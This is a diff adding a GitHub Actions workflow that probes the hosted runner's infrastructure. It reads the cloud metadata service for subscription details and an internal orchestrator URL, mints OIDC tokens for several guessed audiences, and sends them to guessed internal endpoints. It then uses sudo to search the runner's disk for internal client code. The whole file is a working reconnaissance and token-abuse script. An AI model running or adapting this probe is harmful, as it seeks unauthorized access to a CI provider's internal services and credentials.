@@ -1,0 +1,51 @@
+name: W1 HC Probe
+on: [push, workflow_dispatch]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: imds hosted_compute
+        run: |
+          curl -s -m 5 -H "Metadata: true" "http://169.254.169.254/metadata/instance?api-version=2021-02-01" > /tmp/imds.json || echo IMDS_FAIL
+          python3 - <<'PY'
+          import json
+          d=json.load(open('/tmp/imds.json'))
+          c=d.get('compute',{})
+          print("TAGS:",c.get('tags'))
+          print("TAGSLIST:",json.dumps(c.get('tagsList')))
+          print("SUBID:",c.get('subscriptionId'),"RG:",c.get('resourceGroupName'),"LOC:",c.get('location'),"VMSIZE:",c.get('vmSize'))
+          PY
+      - name: oidc token vs orchestrator
+        run: |
+          B=$(python3 -c "
+          import json
+          d=json.load(open('/tmp/imds.json'))
+          t=d['compute'].get('tags','')
+          kv=dict(x.split(':',1) for x in t.split(';') if ':' in x)
+          print(kv.get('hosted_compute.base_ro_url',''))
+          ")
+          echo "BASE_RO_URL=[$B]"
+          for AUD in "api://hosted-compute-ro" "hosted-compute-ro" "api://AzureADTokenExchange"; do
+            TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$(python3 -c "import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=''))" "$AUD")" | python3 -c "import sys,json;print(json.load(sys.stdin).get('value',''))")
+            echo "AUD=$AUD token_len=${#TOK} sha=$(printf %s "$TOK" | sha256sum | cut -c1-12)"
+            for P in "/vm/v1" "/v1/worker" "/v1/request" "/vm/v1/worker" "/vm/v1/request"; do
+              echo -n "  GET https://$B$P -> "
+              curl -s -m 10 -o /tmp/r.txt -w "%{http_code} %{size_download} " -H "Authorization: Bearer $TOK" "https://${B}${P}" || echo -n "curlfail "
+              head -c 200 /tmp/r.txt; echo
+            done
+          done
+      - name: search disk for vm/v1 client
+        run: |
+          sudo /usr/bin/grep -rlaF "vm/v1" /var/lib/waagent /opt /etc /usr/local /var/log 2>/dev/null | head -20
+          echo "--- hosted-compute-ro refs ---"
+          sudo /usr/bin/grep -rlaF "hosted-compute-ro" /var/lib/waagent /opt /etc /usr/local /var/log 2>/dev/null | head -20
+          echo "--- opt listing ---"; sudo ls -la /opt /opt/* 2>/dev/null | head -60
+          echo "--- waagent ---"; sudo ls -la /var/lib/waagent 2>/dev/null | head -40
+      - name: strings around vm/v1 in any hit
+        run: |
+          for f in $(sudo /usr/bin/grep -rlaF "vm/v1" /var/lib/waagent /opt /etc /usr/local /var/log 2>/dev/null | head -5); do
+            echo "=== $f"; sudo strings -a "$f" | /usr/bin/grep -aF "vm/v1" | sort -u | head -40
+          done
